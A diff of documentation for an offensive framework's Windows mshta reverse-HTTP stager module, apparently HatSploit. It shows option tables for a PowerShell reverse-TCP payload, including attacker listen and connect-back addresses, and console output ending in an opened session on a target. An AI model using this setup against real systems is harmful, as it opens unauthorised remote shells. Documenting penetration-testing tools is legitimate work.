@@ -11,22 +11,23 @@ So, let's use `exploit/windows/stager/mshta_reverse_http` module to start server
  
 Module Options (exploit/windows/stager/mshta_reverse_http):
  
-    Option     Value                                     Required    Description                      
-    ------     -----                                     --------    -----------                      
-    FOREVER    no                                        no          Start listener forever.          
-    PAYLOAD    windows/generic/powershell_reverse_tcp    yes         Payload to use.                  
-    SHOST      192.168.2.110                             yes         Host to start http server on.    
-    SPORT      8080                                      yes         Port to start http server on.    
-    SRVHOST    0.0.0.0                                   yes         Local host to listen on.         
-    SRVPORT    8888                                      yes         Local port to listen on.         
+    Option     Value                                     Required    Description                            
+    ------     -----                                     --------    -----------                            
+    FOREVER    no                                        no          Start listener forever.                
+    LHOST      0.0.0.0                                   yes         Local host to listen on.               
+    LPORT      8888                                      yes         Local port to listen on.               
+    PAYLOAD    windows/generic/powershell_reverse_tcp    yes         Payload to use.                        
+    SRVHOST    0.0.0.0                                   yes         Local host to start http server on.    
+    SRVPORT    8080                                      yes         Local port to start http server on.    
+    URLPATH    /                                         yes         File path on server.                   
  
  
 Payload Options (windows/generic/powershell_reverse_tcp):
  
-    Option    Value            Required    Description    
-    ------    -----            --------    -----------    
-    LHOST     192.168.2.110    yes         Local host.    
-    LPORT     8888             yes         Local port.
+    Option    Value           Required    Description           
+    ------    -----           --------    -----------           
+    CBHOST    192.168.1.95    yes         Connect-back host.    
+    CBPORT    8888            yes         Connect-back port.
 
 (hsf: exploit: Windows mshta.exe Reverse HTTP Stager)>
 ```
@@ -39,17 +40,14 @@ After this command executed, we will get the session.
 
 ```
 (hsf: exploit: Windows mshta.exe Reverse HTTP Stager)> run
-[*] Starting http server on port 8080...
+[*] Starting HTTP server on port 8080...
+[*] Listening on port 8888...
 [*] Serving payload on http server...
 [*] Listening for connections...
-[*] Listening on port 8888...
-[+] Connection from 192.168.2.114!
+[+] Connection from 192.168.56.101!
 [*] Sending payload stage...
 [+] Payload sent successfully!
-[*] Connecting to 192.168.2.114...
-[*] Establishing connection...
-[*] Listening on port 8888...
-[*] Connecting to 192.168.2.114...
+[*] Connecting to 192.168.56.101...
 [*] Establishing connection...
 [+] Session 0 opened!
 (hsf: exploit: Windows mshta.exe Reverse HTTP Stager)>
